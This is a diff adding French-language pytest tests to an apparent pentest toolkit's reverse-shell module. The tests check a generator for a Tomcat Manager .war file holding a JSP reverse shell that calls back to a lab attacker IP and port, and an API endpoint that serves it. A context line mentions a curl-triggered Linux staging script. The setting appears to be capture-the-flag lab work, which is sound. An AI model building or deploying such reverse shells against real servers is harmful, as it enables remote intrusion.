@@ -22,6 +22,31 @@ def _make_ws(client):
 
 # ── staging (logique pure) ────────────────────────────────────────────────────
 
+def test_build_war_est_un_zip_valide_avec_un_seul_jsp():
+    """Le .war du Tomcat Manager (Jerry) : un seul .jsp à la racine, qui relaie bien lhost/lport."""
+    import io
+    import zipfile
+    name, data = revshells.build_war("10.10.14.5", 4444, "p0wned")
+    assert name == "p0wned"
+    z = zipfile.ZipFile(io.BytesIO(data))
+    assert z.namelist() == ["p0wned.jsp"]
+    jsp = z.read("p0wned.jsp").decode()
+    assert '"10.10.14.5"' in jsp and "port=4444" in jsp
+    with pytest.raises(ValueError):
+        revshells.build_war("pas-une-ip", 4444)
+
+
+def test_api_revshell_war_telecharge_le_fichier(client):
+    import io
+    import zipfile
+    r = client.get("/api/revshells/war", headers=H, params={"lhost": "10.10.14.5", "lport": 4444})
+    assert r.status_code == 200 and r.headers["content-type"] == "application/java-archive"
+    assert 'filename="shell.war"' in r.headers["content-disposition"]
+    assert zipfile.ZipFile(io.BytesIO(r.content)).namelist() == ["shell.jsp"]
+    r = client.get("/api/revshells/war", headers=H, params={"lhost": "pas-une-ip", "lport": 4444})
+    assert r.status_code == 400
+
+
 def test_staging_linux_sert_un_sh_et_un_trigger_curl():
     plan = revshells.staging("10.10.14.2", 4444, "linux", 8000)
     assert plan["filename"] == "rev.sh"
